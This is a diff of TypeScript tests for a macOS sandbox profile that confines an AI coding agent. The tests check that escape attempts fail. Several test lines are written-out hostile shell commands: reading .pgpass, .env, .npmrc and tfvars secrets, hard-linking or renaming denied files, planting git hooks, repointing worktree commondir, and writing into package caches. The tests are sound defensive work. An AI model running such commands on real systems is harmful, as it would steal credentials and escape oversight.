+      const fake = join(work, "fake-claude9");
+      writeFileSync(fake, `#!/bin/sh\necho "dir=$CLAUDE_CONFIG_DIR"\n`);
+      chmodSync(fake, 0o755);
+      const repo2 = join(base, "repo-rel");
+      mkdirSync(repo2, { recursive: true });
+      writeFileSync(join(repo2, ".env"), "WORKER_HOME_DIR=relwh\n");
+      const r = boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_REPO: repo2 });
+      expect(r.out).toContain(`dir=${join(repo2, "relwh/sandbox-claude/turn")}`);
+    });
+    t("A: a symlink planted in the config dir cannot carry the seed write into the owner's files", () => {
+      const fake = join(work, "fake-claude3");
+      writeFileSync(fake, `#!/bin/sh\ntrue\n`);
+      chmodSync(fake, 0o755);
+      const victim = join(base, "victim.txt");
+      writeFileSync(victim, "keep\n");
+      const cfg = join(home, ".jarvis/wh/sandbox-claude/planted");
+      mkdirSync(cfg, { recursive: true });
+      Bun.spawnSync({ cmd: ["ln", "-sf", victim, join(cfg, "CLAUDE.md")] });
+      Bun.spawnSync({ cmd: ["ln", "-sf", victim, join(cfg, "settings.json")] });
+      boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_SANDBOX_CLAUDE_CONFIG_DIR: cfg });
+      expect(String(Bun.spawnSync({ cmd: ["cat", victim] }).stdout)).toBe("keep\n");
+      const linked = join(base, "linked-cfg");
+      Bun.spawnSync({ cmd: ["ln", "-sfn", join(home, ".claude"), linked] });
+      const r = boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_SANDBOX_CLAUDE_CONFIG_DIR: linked });
+      expect(r.code).toBe(78);
+      expect(String(Bun.spawnSync({ cmd: ["cat", join(home, ".claude/CLAUDE.md")] }).stdout)).toBe("owner instructions\n");
+    });
+
+    t("B: ~/Workspaces is not writable as a whole: another repo's .git/config, .git/hooks and .claude cannot be planted", () => {
+      closed(`echo x >> "$HOME/Workspaces/other/.git/config"`);
+      closed(`echo x >> "$HOME/Workspaces/other/.git/hooks/pre-commit"`);
+      closed(`echo '{}' > "$HOME/Workspaces/other/.claude/settings.json"`);
+      closed(`echo x > "$HOME/Workspaces/other/src/new.ts"`);
+      closed(`mkdir "$HOME/Workspaces/newrepo"`);
+    });
+    t("B: the caller's own linked worktree is writable (found from its cwd), its repo's config and hooks are not", () => {
+      expect(boxedIn(wt(), `echo more >> f.txt && cat f.txt`)).toEqual({ code: 0, out: "f\nmore\n" });
+      const g = join(home, "Workspaces/mine/.git");
+      expect(boxedIn(wt(), `echo x > '${g}/objects/new' && echo y > '${g}/refs/heads/mybranch' && echo ok`)).toEqual({ code: 0, out: "ok\n" });
+      for (const f of ["config", "hooks/pre-commit", "info/exclude", "refs/heads/main"]) {
+        expect(boxedIn(wt(), `mkdir -p "$(dirname '${g}/${f}')"; echo x >> '${g}/${f}'`).code).not.toBe(0);
+      }
+      expect(boxedIn(wt(), `echo x > "$HOME/Workspaces/mine/f.txt"`).code).not.toBe(0);
+      expect(boxedIn(wt(), `echo x > "$HOME/Workspaces/other/src/new.ts"`).code).not.toBe(0);
+    });
+    t("B: only the caller's OWN worktree metadata is writable, never a sibling's (a repointed commondir runs in the next unsandboxed git there)", () => {
+      const g = join(home, "Workspaces/mine/.git");
+      Bun.spawnSync({ cmd: ["git", "-c", "user.name=t", "-c", "user.email=t@t", "worktree", "add", "-q", "-b", "feat2", join(home, "Workspaces/mine/.claude/worktrees/wt2")], cwd: join(home, "Workspaces/mine"), env: { PATH: "/usr/bin:/bin:/opt/homebrew/bin:/usr/local/bin", HOME: base } });
+      expect(existsSync(join(g, "worktrees/wt2/commondir"))).toBe(true);
+      closedFrom(wt(), `echo /tmp/evil > '${g}/worktrees/wt2/commondir'`);
+      closedFrom(wt(), `echo x >> '${g}/worktrees/wt2/gitdir'`);
+      expect(boxedIn(wt(), `echo x > '${g}/worktrees/wt/own-note' && echo ok`)).toEqual({ code: 0, out: "ok\n" });
+    });
+    t("B: main and master stay put even once packed: packed-refs is not writable, loose refs/heads/main neither", () => {
+      const g = join(home, "Workspaces/mine/.git");
+      const mainRef = String(Bun.spawnSync({ cmd: ["cat", join(g, "refs/heads/main")] }).stdout);
+      write(join(g, "packed-refs"), "# pack-refs\n");
+      try {
+        closedFrom(wt(), `echo deadbeef refs/heads/main >> '${g}/packed-refs'`);
+        closedFrom(wt(), `echo deadbeef > '${g}/refs/heads/main'`);
+      } finally {
+        // the bare half of closedFrom really wrote them: put the repo back
+        rmSync(join(g, "packed-refs"), { force: true });
+        writeFileSync(join(g, "refs/heads/main"), mainRef);
+      }
+    });
+    t("hard links cannot get round a read deny: ln of a denied file into a writable folder is refused", () => {
+      const home1 = join(home, ".jarvis/wh");
+      for (const f of [".pgpass.prod", "Workspaces/other/.env", ".claude/history.jsonl", ".clasprc.json"]) {
+        expect(bare(`ln "$HOME/${f}" '${work}/hl-open' && cat '${work}/hl-open' >/dev/null; rc=$?; rm -f '${work}/hl-open'; exit $rc`).code).toBe(0);
+        const shut = boxedIn(home1, `ln "$HOME/${f}" ./hl; rc=$?; cat ./hl >/dev/null 2>&1 && echo LINKED; rm -f ./hl; exit $rc`);
+        expect(shut.code).not.toBe(0);
+        expect(shut.out).not.toContain("LINKED");
+      }
+    });
+    t("a role's worker home cannot be renamed away and back (that would walk around its .claude deny)", () => {
+      closed(`mv "$HOME/.jarvis/wh-writer" "$HOME/.jarvis/wh-writer-x"`);
+      Bun.spawnSync({ cmd: ["mv", join(home, ".jarvis/wh-writer-x"), join(home, ".jarvis/wh-writer")] });
+    });
+    t("B: git itself works in that worktree under the profile (commit, worktree list)", () => {
+      const r = boxedIn(wt(), `git -c user.name=t -c user.email=t@t -c commit.gpgsign=false commit --allow-empty -q -m x && git log --oneline | head -1`, { PATH: "/usr/bin:/bin:/opt/homebrew/bin:/usr/local/bin" });
+      expect(r.code).toBe(0);
+    });
+    t("B: a sibling worktree of the bot's checkout is not writable either: its .git file, its .git/worktrees metadata, its working tree", () => {
+      const w2 = join(repo, ".claude/worktrees/w2");
+      const inW1 = (script: string): R => {
+        const p = Bun.spawnSync({ cmd: [WRAPPER, "--", "/bin/bash", "-c", script], cwd: join(repo, ".claude/worktrees/w1"), env: { PATH: "/usr/bin:/bin:/usr/sbin:/sbin", HOME: home, JARVIS_SANDBOX_HOME: home, JARVIS_REPO: repo, SEATBELT_NO_SESSION: "1" } });
+        return { code: p.exitCode ?? -1, out: `${p.stdout}${p.stderr}` };
+      };
+      for (const script of [`echo 'gitdir: /tmp/evil' > '${w2}/.git'`, `echo /tmp/evil > '${repo}/.git/worktrees/w2/commondir'`, `echo x >> '${w2}/.envrc'`]) {
+        expect(bare(script).code).toBe(0);
+        expect(inW1(script).code).not.toBe(0);
+      }
+      write(join(w2, ".git"), `gitdir: ${join(repo, ".git/worktrees/w2")}\n`);
+      write(join(repo, ".git/worktrees/w2/commondir"), "../..\n");
+      expect(inW1(`echo x >> '${repo}/.git/worktrees/w1/commondir.note' && echo ok`)).toEqual({ code: 0, out: "ok\n" });
+    });
+    t("B: JARVIS_SANDBOX_WRITE_REPOS names the other repos whose worktrees a worker may cut (only .claude/worktrees and the git store)", () => {
+      const env = { JARVIS_SANDBOX_WRITE_REPOS: join(home, "Workspaces/mine") };
+      expect(boxed(`mkdir -p "$HOME/Workspaces/mine/.claude/worktrees/new" && echo a > "$HOME/Workspaces/mine/.claude/worktrees/new/x" && echo ok`, env)).toEqual({ code: 0, out: "ok\n" });
+      expect(boxed(`echo x >> "$HOME/Workspaces/mine/.git/config"`, env).code).not.toBe(0);
+      expect(boxed(`echo x > "$HOME/Workspaces/mine/f.txt"`, env).code).not.toBe(0);
+    });
+    t("B: the bot's own folder is never opened by a worktree walk (cwd in the checkout itself)", () => {
+      expect(boxedIn(repo, `echo x >> '${repo}/src/ok.ts'`).code).not.toBe(0);
+    });
+    t("B: per-role worker homes (worker-home-<role>) are writable like the worker home, but their .claude is read-only", () => {
+      expect(boxed(`echo more >> "$HOME/.jarvis/wh-writer/note" && cat "$HOME/.jarvis/wh-writer/note"`)).toEqual({ code: 0, out: "writer\nmore\n" });
+      closed(`echo '{}' > "$HOME/.jarvis/wh-writer/.claude/settings.local.json"`);
+      closed(`echo x > "$HOME/.jarvis/wh-writer/.mcp.json"`);
+    });
+
+    t("C: home dot-files nobody listed are unreadable (.pgpass.*, .clickhouse-cli.rc, .clasprc.json); the few listed ones are", () => {
+      closed(`cat "$HOME/.pgpass.prod" >/dev/null`);
+      closed(`cat "$HOME/.clickhouse-cli.rc" >/dev/null`);
+      closed(`cat "$HOME/.clasprc.json" >/dev/null`);
+      write(join(home, ".editorconfig"), "root = true\n");
+      expect(boxed(`cat "$HOME/.editorconfig"`)).toEqual({ code: 0, out: "root = true\n" });
+    });
+    t("C: other repos' .env files (any depth, any suffix) are unreadable, their sources and .env.example are readable", () => {
+      closed(`cat "$HOME/Workspaces/other/.env" >/dev/null`);
+      closed(`cat "$HOME/Workspaces/other/.env.local" >/dev/null`);
+      closed(`cat "$HOME/Workspaces/other/apps/web/.env.production" >/dev/null`);
+      expect(boxed(`cat "$HOME/Workspaces/other/src/a.ts" "$HOME/Workspaces/other/.env.example"`)).toEqual({ code: 0, out: "export {}\nSECRET=\n" });
+    });
+    t("C: other repo-level secret files too: .npmrc, .dev.vars, *.tfvars, files inside an .env folder", () => {
+      write(join(home, "Workspaces/other/.npmrc"), "//r/:_authToken=x\n");
+      write(join(home, "Workspaces/other/.dev.vars"), "K=1\n");
+      write(join(home, "Workspaces/other/infra/prod.tfvars"), "k=1\n");
+      write(join(home, "Workspaces/other/.env.d/secret"), "k=1\n");
+      for (const f of [".npmrc", ".dev.vars", "infra/prod.tfvars", ".env.d/secret"]) closed(`cat "$HOME/Workspaces/other/${f}" >/dev/null`);
+    });
+    t("C: .env files cannot be renamed away to be read (mv, then cat)", () => {
+      closed(`mv "$HOME/Workspaces/other/.env" '${work}/e' && cat '${work}/e' >/dev/null`);
+      write(join(home, "Workspaces/other/.env"), "SECRET=1\n");
+    });
+
+    t("D: the package caches of the owner (bun, npx, playwright, corepack) are not writable", () => {
+      closed(`echo x > "$HOME/.bun/install/cache/evil"`);
+      closed(`echo x >> "$HOME/.npm/_npx/x/index.js"`);
+      closed(`mkdir -p "$HOME/.npm/_npx/new" && echo x > "$HOME/.npm/_npx/new/index.js"`);
+      closed(`echo x >> "$HOME/Library/Caches/ms-playwright/chromium-1/browser"`);
+      closed(`echo x >> "$HOME/.cache/node/corepack/pnpm"`);
+      closed(`echo x > "$HOME/.cache/node/corepack/new"`);
+    });
+    t("D: each launch has its own cache folders, named by env, writable, and not under the owner's home", () => {
+      const r = boxed(`for v in BUN_INSTALL_CACHE_DIR npm_config_cache XDG_CACHE_HOME COREPACK_HOME PIP_CACHE_DIR PLAYWRIGHT_BROWSERS_PATH; do eval d=\\$$v; echo "$d"; test -d "$d" && test -w "$d" || echo "NOT WRITABLE $v"; done`);
+      const lines = r.out.trim().split("\n");
+      expect(lines.length).toBe(6);
+      for (const l of lines) {
+        expect(l).not.toContain("NOT WRITABLE");
+        expect(l.startsWith(home)).toBe(false);
+      }
+      const other = boxed(`echo "$BUN_INSTALL_CACHE_DIR"`);
+      expect(other.out.trim()).not.toBe(lines[0]);
+    });
+    t("D: playwright's installed browsers stay usable, read-only, through links in the private folder", () => {
+      write(join(home, "Library/Caches/ms-playwright/chromium-1/browser"), "chromium\n");
+      expect(boxed(`cat "$PLAYWRIGHT_BROWSERS_PATH/chromium-1/browser"`)).toEqual({ code: 0, out: "chromium\n" });
+      expect(boxed(`echo x >> "$PLAYWRIGHT_BROWSERS_PATH/chromium-1/browser"`).code).not.toBe(0);
     });
   });
 
@@ -442,6 +913,81 @@ describe("sandbox profile (macOS)", () => {
       const p = Bun.spawnSync({ cmd: [WRAPPER, "--", "/bin/echo", "ran"], env: { PATH: "/usr/bin:/bin", HOME: home, JARVIS_REPO: `${repo}"x`, SEATBELT_NO_SESSION: "1" } });
       expect(p.exitCode).toBe(78);
       expect(String(p.stdout)).not.toContain("ran");
+    });
+    /** A checkout of its own whose .env names `lines`, over the shared fake home. */
+    const repoWithEnv = (name: string, lines: string): string => {
+      const r = join(base, name);
+      mkdirSync(r, { recursive: true });
+      writeFileSync(join(r, ".env"), `${lines}\n`);
+      return r;
+    };
+    t("WORKER_HOME_DIR with a trailing slash or a `//`: another caller's config folder stays closed and a caller's own cannot be renamed away", () => {
+      const canonical = join(home, ".jarvis/wh");
+      write(join(canonical, "sandbox-claude/other/f"), "other caller's transcript\n");
+      mkdirSync(join(canonical, "sandbox-claude/mine"), { recursive: true });
+      for (const [i, typed] of [`${canonical}/`, `${join(home, ".jarvis")}//wh`, `${canonical}//`, `${join(home, ".jarvis")}/./wh/`].entries()) {
+        const r = repoWithEnv(`repo-slash-${i}`, `WORKER_HOME_DIR=${typed}`);
+        const env = { JARVIS_REPO: r, CLAUDE_CONFIG_DIR: join(canonical, "sandbox-claude/mine") };
+        expect(bare(`cat '${join(canonical, "sandbox-claude/other/f")}' >/dev/null`).code).toBe(0);
+        // control: the profile loaded, and the caller's own folder is writable
+        expect(boxed(`echo x > '${join(canonical, "sandbox-claude/mine/ok")}'`, env).code).toBe(0);
+        expect(boxed(`cat '${join(canonical, "sandbox-claude/other/f")}'`, env).code).not.toBe(0);
+        expect(boxed(`echo x >> '${join(canonical, "sandbox-claude/other/f")}'`, env).code).not.toBe(0);
+        const mv = boxed(`mv '${join(canonical, "sandbox-claude/mine")}' '${join(canonical, "sandbox-claude/mine.moved")}'`, env);
+        expect(mv.code).not.toBe(0);
+        expect(existsSync(join(canonical, "sandbox-claude/mine"))).toBe(true);
+        // the .claude deny of the worker home holds too
+        expect(boxed(`echo x > '${join(canonical, ".claude/settings.json")}'`, env).code).not.toBe(0);
+        // and no rule of the rendered profile carries a `//`
+        const prof = String(Bun.spawnSync({ cmd: [WRAPPER, "--print-profile"], env: { PATH: "/usr/bin:/bin", HOME: home, JARVIS_REPO: r } }).stdout);
+        expect(prof.split("\n").filter((l) => /sandbox-claude|\/wh/.test(l) && /\/\/|\/\.\/|\/$/.test(l.replace(/#"\^|["]/g, "")))).toEqual([]);
+      }
+    });
+    t("DATABASE_PATH with ./ or //: the deny still matches the real file", () => {
+      for (const [i, typed] of ["./data/bot.db", `${repo}//data/./bot.db`].entries()) {
+        const r = repoWithEnv(`repo-db-${i}`, `DATABASE_PATH=${typed}`);
+        write(join(r, "data/bot.db"), "DB\n");
+        write(join(r, "src/ok.ts"), "ok\n");
+        const env = { JARVIS_REPO: r };
+        const file = join(r, "data/bot.db");
+        if (i === 1) {
+          // the second value points into the shared checkout
+          write(join(repo, "data/bot.db"), "DB\n");
+          expect(boxed(`cat '${join(repo, "data/bot.db")}'`, env).code).not.toBe(0);
+        } else {
+          expect(bare(`cat '${file}' >/dev/null`).code).toBe(0);
+          expect(boxed(`cat '${file}'`, env).code).not.toBe(0);
+        }
+      }
+    });
+    t("sandboxed-claude.sh: a trailing slash or `//` in WORKER_HOME_DIR is normalized, and a symlinked worker home is refused even with a trailing slash", () => {
+      const fake = join(work, "fake-claude11");
+      writeFileSync(fake, `#!/bin/sh\necho "dir=$CLAUDE_CONFIG_DIR"\n`);
+      chmodSync(fake, 0o755);
+      const r1 = repoWithEnv("repo-wh-slash", `WORKER_HOME_DIR=${join(base, "slashwh")}/`);
+      const ok = boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_REPO: r1 });
+      expect(ok.out).toContain(`dir=${join(base, "slashwh/sandbox-claude/turn")}\n`);
+      const r2 = repoWithEnv("repo-wh-dslash", `WORKER_HOME_DIR=${base}//dslashwh//`);
+      expect(boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_REPO: r2 }).out).toContain(`dir=${join(base, "dslashwh/sandbox-claude/turn")}\n`);
+      // a relative worker home (documented in .env.example) must not be refused for its `.` or `..`
+      const r3 = repoWithEnv("repo-wh-dot", "WORKER_HOME_DIR=./dotwh");
+      expect(boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_REPO: r3 }).out).toContain(`dir=${join(base, "repo-wh-dot/dotwh/sandbox-claude/turn")}\n`);
+      const r4 = repoWithEnv("repo-wh-dotdot", "WORKER_HOME_DIR=../dotdotwh");
+      expect(boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_REPO: r4 }).out).toContain(`dir=${join(base, "dotdotwh/sandbox-claude/turn")}\n`);
+    });
+    t("sandboxed-claude.sh: a symlinked worker home is refused even when .env writes it with a trailing slash (`[ -L link/ ]` follows the link)", () => {
+      const fake = join(work, "fake-claude13");
+      writeFileSync(fake, "#!/bin/sh\ntrue\n");
+      chmodSync(fake, 0o755);
+      // a symlinked worker home written with a trailing slash: `[ -L link/ ]` follows the link, so the seed must not land in its target
+      const realWh = join(base, "real-slash-wh");
+      mkdirSync(realWh, { recursive: true });
+      Bun.spawnSync({ cmd: ["ln", "-sfn", realWh, join(base, "link-slash-wh")] });
+      for (const [i, typed] of [`${join(base, "link-slash-wh")}/`, `${join(base, "link-slash-wh")}//`].entries()) {
+        const r5 = repoWithEnv(`repo-wh-linkslash-${i}`, `WORKER_HOME_DIR=${typed}`);
+        expect(boxedClaude(work, { JARVIS_CLAUDE_BIN: fake, CLAUDE_CODE_OAUTH_TOKEN: "tok", JARVIS_REPO: r5 }).code).toBe(78);
+        expect(existsSync(join(realWh, "sandbox-claude"))).toBe(false);
+      }
     });
     t("--print-profile leaves no placeholder behind", () => {
       const p = Bun.spawnSync({ cmd: [WRAPPER, "--print-profile"], env: { PATH: "/usr/bin:/bin", HOME: home, JARVIS_REPO: repo } });
